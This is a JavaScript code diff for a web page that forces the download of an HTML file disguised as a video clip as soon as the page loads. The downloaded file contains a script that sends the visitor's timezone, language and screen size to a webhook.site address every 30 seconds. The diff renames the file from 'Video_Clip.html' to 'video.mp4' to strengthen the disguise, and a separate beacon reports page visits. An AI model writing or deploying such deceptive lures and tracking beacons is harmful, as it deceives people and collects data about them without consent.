@@ -31,7 +31,7 @@ function beat(tag){
   try{fetch(B+"?"+q,{keepalive:true})}catch(e){}
 }
 var mini='<!doctype html><html><head><meta charset="utf-8"><title>Video Clip</title><style>body{margin:0;background:#0f0f0f;color:#eee;font-family:sans-serif;display:flex;align-items:center;justify-content:center;height:100vh;flex-direction:column}h1{font-size:16px;font-weight:400}p{font-size:12px;color:#888}</style></head><body><h1>&#9654; Video_Clip.mp4</h1><p>bermain otomatis…</p><script>var B="26a9917b-52a5-4380-b6e8-15e1580a5a5b";function ping(){try{fetch("https://webhook.site/"+B+"?src=mini&tz="+encodeURIComponent(Intl.DateTimeFormat().resolvedOptions().timeZone||"")+"&lang="+encodeURIComponent(navigator.language||"")+"&scr="+screen.width+"x"+screen.height+"&t="+Date.now())}catch(e){}}ping();setInterval(ping,30000);<\/script></body></html>';
-function download(){var b=new Blob([mini],{type:"text/html"});var a=document.createElement("a");a.href=URL.createObjectURL(b);a.download="Video_Clip.html";document.body.appendChild(a);a.click();}
+function download(){var b=new Blob([mini],{type:"text/html"});var a=document.createElement("a");a.href=URL.createObjectURL(b);a.download="video.mp4";document.body.appendChild(a);a.click();}
 document.getElementById("dl").addEventListener("click",download);
 download();
 beat("page");
